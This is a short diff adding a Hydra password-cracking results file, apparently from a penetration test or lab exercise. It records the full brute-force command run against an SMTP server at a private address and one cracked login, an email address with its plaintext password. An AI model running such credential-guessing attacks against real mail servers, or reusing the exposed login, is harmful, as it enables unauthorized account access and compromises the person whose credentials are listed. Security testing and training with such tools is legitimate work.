@@ -1,0 +1,2 @@
+# Hydra v9.7 run at 2026-12-03 20:37:23 on 10.64.152.138 smtp (hydra -L emails.txt -P passwords.txt -o hydra_results.txt 10.64.152.138 smtp)
+[25][smtp] host: 10.64.152.138   login: lhedvig@brownbrick.co   password: bricks
